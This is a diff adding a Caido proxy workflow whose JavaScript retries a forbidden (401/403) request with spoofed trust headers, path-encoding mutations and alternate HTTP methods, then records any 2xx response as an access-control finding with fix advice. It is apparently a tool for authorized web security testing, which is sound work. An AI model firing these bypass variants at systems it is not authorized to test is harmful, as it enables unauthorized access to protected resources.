@@ -1,0 +1,91 @@
+{
+  "description": "Takes a forbidden request (right-click one that returns 401/403) and throws the full bypass arsenal at it: - IP-spoof / trust headers (X-Forwarded-For, X-Original-URL, etc.) - Path mutations (/admin -> /admin/, /./admin, /admin/..;/, %2e, case)",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 0
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 2
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "active_start",
+        "definition_id": "caido/active-start",
+        "display": {
+          "x": 80,
+          "y": 40
+        },
+        "id": 0,
+        "inputs": [],
+        "name": "Active Start",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "active_end",
+        "definition_id": "caido/active-end",
+        "display": {
+          "x": 80,
+          "y": 340
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Active End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 80,
+          "y": 180
+        },
+        "id": 2,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$active_start.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$active_start.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * ============================================================================\n *  ACTIVE WORKFLOW \u2014 401/403 Bypass (headers + path + method)\n * ============================================================================\n *  WHAT IT DOES\n *    Takes a forbidden request (right-click one that returns 401/403) and throws\n *    the full bypass arsenal at it:\n *      - IP-spoof / trust headers (X-Forwarded-For, X-Original-URL, etc.)\n *      - Path mutations (/admin -> /admin/, /./admin, /admin/..;/, %2e, case)\n *      - HTTP method changes (GET -> POST, HEAD, OPTIONS, TRACE, custom)\n *    Reports any variant that flips the status to 2xx.\n *\n *  HOW TO RUN\n *    Right-click a 401/403 request -> Run workflow -> 403 Bypass.\n *\n *  @param {HttpInput} input\n *  @param {SDK} sdk\n * ============================================================================\n */\nexport async function run({ request, response }, sdk) {\n  if (!request) { sdk.console.log(\"403 Bypass: no request.\"); return; }\n\n  const origCode = response ? response.getCode() : \"?\";\n  const path = request.getPath();\n  const method = request.getMethod();\n  const isOk = (c) => c >= 200 && c < 300;\n\n  const report = async (how, res) => {\n    const code = res.response.getCode();\n    sdk.console.log(`[403 Bypass] ${how} -> ${code}`);\n    await sdk.findings.create({\n      title: `Access-control bypass (${origCode} -> ${code}) via ${how}`,\n      description:\n        `Original ${method} ${path} on ${request.getHost()} returned ${origCode}. ` +\n        `Bypass technique \"${how}\" returned ${code}. Verify the body contains real protected content ` +\n        `(not a 200 error page). Fix: enforce authorization server-side on the canonical route; don't ` +\n        `trust client headers, URL casing, or trailing-slash/encoding variants.`,\n      reporter: \"Active: 403 Bypass\",\n      request: res.request,\n    });\n  };\n\n  // ---- 1) Header tricks ----\n  const headerTricks = [\n    [\"X-Forwarded-For\", \"127.0.0.1\"], [\"X-Forwarded-For\", \"localhost\"],\n    [\"X-Real-IP\", \"127.0.0.1\"], [\"X-Originating-IP\", \"127.0.0.1\"],\n    [\"X-Remote-IP\", \"127.0.0.1\"], [\"X-Client-IP\", \"127.0.0.1\"],\n    [\"X-Forwarded-Host\", \"localhost\"], [\"X-Host\", \"localhost\"],\n    [\"X-Original-URL\", path], [\"X-Rewrite-URL\", path],\n    [\"X-Custom-IP-Authorization\", \"127.0.0.1\"], [\"Referer\", `https://${request.getHost()}${path}`],\n  ];\n  for (const [h, v] of headerTricks) {\n    try {\n      const spec = request.toSpec();\n      spec.setHeader(h, v);\n      const res = await sdk.requests.send(spec);\n      if (isOk(res.response.getCode())) { await report(`header ${h}: ${v}`, res); return; }\n    } catch (e) {}\n  }\n\n  // ---- 2) Path mutations ----\n  const seg = path.replace(/\\/+$/, \"\");\n  const pathTricks = [\n    `${path}/`, `${seg}/.`, `${seg}%2f`, `${seg}/..;/`, `${seg}/;/`, `${seg}%20`,\n    `${seg}%09`, `${seg}?`, `${seg}#`, `${seg}.json`, `${seg}..;/`,\n    seg.replace(/\\/([^/]+)$/, (m, s) => \"/\" + s.toUpperCase()),  // case change last segment\n    seg.replace(/\\/([^/]+)$/, (m, s) => \"/%2e/\" + s),            // /./seg\n  ];\n  for (const np of pathTricks) {\n    try {\n      const spec = request.toSpec();\n      try { spec.setPath(np); } catch (e) { continue; }\n      const res = await sdk.requests.send(spec);\n      if (isOk(res.response.getCode())) { await report(`path ${np}`, res); return; }\n    } catch (e) {}\n  }\n\n  // ---- 3) Method changes ----\n  for (const m of [\"POST\", \"HEAD\", \"OPTIONS\", \"PUT\", \"TRACE\", \"PATCH\", \"GETX\", \"CONNECT\"]) {\n    if (m === method) continue;\n    try {\n      const spec = request.toSpec();\n      try { spec.setMethod(m); } catch (e) { continue; }\n      const res = await sdk.requests.send(spec);\n      if (isOk(res.response.getCode())) { await report(`method ${m}`, res); return; }\n    } catch (e) {}\n  }\n\n  sdk.console.log(\"403 Bypass: no bypass found with header/path/method tricks.\");\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "Javascript",
+        "version": "0.1.0"
+      }
+    ]
+  },
+  "id": "a4b064f1-028c-41ac-803d-082710de911c",
+  "kind": "active",
+  "name": "401/403 Bypass (headers + path + method)"
+}
